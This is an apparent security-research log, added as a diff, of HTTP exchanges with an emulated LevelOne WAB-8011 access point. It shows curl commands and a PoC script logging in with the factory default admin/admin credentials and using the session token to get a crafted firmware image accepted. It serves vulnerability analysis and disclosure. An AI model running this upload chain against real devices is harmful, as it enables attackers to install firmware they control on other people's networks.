@@ -1,0 +1,50 @@
+B13-19 LevelOne WAB-8011 V1 (Build20191219100710) -- HTTP exchanges with the emulated device, 2026-12-28.
+Vendor mini_httpd of the guest (10.0.2.15:80) reached as 127.0.0.1:18139 inside the QEMU network namespace.
+Responses are the captured bytes ('curl -i'); tab characters inside the vendor JSON are shown as single spaces.
+img_B.bin = poc image built by poc/make_poc_image.py (14,942,208 bytes, md5 87471c23577be709f1b6d86b9a9ed183):
+three magic values + a marker string, everything else zero.
+
+# [1] control: wrong password
+$ curl -s -i --max-time 30 -X POST http://127.0.0.1:18139/cgi-bin/login --data 'opcode=1&username=admin&password=WRONG-PW-b13-19'
+HTTP/1.0 200 OK
+Content-type: text/html
+{"result":  "3","token":  "","clientip":  "10.0.2.2"}
+
+# [2] factory-default credentials admin/admin -> session token issued
+$ curl -s -i --max-time 30 -X POST http://127.0.0.1:18139/cgi-bin/login --data 'opcode=1&username=admin&password=admin'
+HTTP/1.0 200 OK
+Content-type: text/html
+{"result":  "1","token":  "851CA29BA4726778","clientip":  "10.0.2.2"}
+
+# [3] upload WITHOUT a session cookie -> rejected; guest: 'ls: /tmp/upgrade_sw.bin: No such file or directory'
+$ curl -s -i --max-time 180 'http://127.0.0.1:18139/cgi-bin/devmanage?opcode=4&UPGRADE_RESET=0' -F filename=@<work>/poc/img_B.bin
+HTTP/1.0 200 OK
+Content-type: text/html
+{"result":"-1"}
+
+# [4] same upload WITH the session of [2] (Cookie stork=<token>) -> accepted
+$ curl -s -i --max-time 180 'http://127.0.0.1:18139/cgi-bin/devmanage?opcode=4&UPGRADE_RESET=0' -b 'stork=851CA29BA4726778' -F filename=@<work>/poc/img_B.bin
+HTTP/1.0 200 OK
+Content-type: text/html
+{"result":"0","lanip":"192.168.188.253"}
+
+# [5] poc/poc_web_upload.py on a fresh boot: --password WRONG-PW-b13-19
+$ python3 poc/poc_web_upload.py --image poc/img_B.bin --password WRONG-PW-b13-19
+POST /cgi-bin/login
+>> application/x-www-form-urlencoded
+<< 200 OK
+<< {"result":  "3","token":  "","clientip":  "10.0.2.2"}
+login failed (result != 1), nothing uploaded
+
+# [6] poc/poc_web_upload.py with the defaults (admin/admin)
+$ python3 poc/poc_web_upload.py --image poc/img_B.bin
+POST /cgi-bin/login
+>> application/x-www-form-urlencoded
+<< 200 OK
+<< {"result":  "1","token":  "C5974F7964305D41","clientip":  "10.0.2.2"}
+POST /cgi-bin/devmanage?opcode=4&UPGRADE_RESET=0
+>> multipart/form-data
+<< 200 OK
+<< {"result":"0","lanip":"192.168.188.253"}
+RESULT: upload ACCEPTED
+
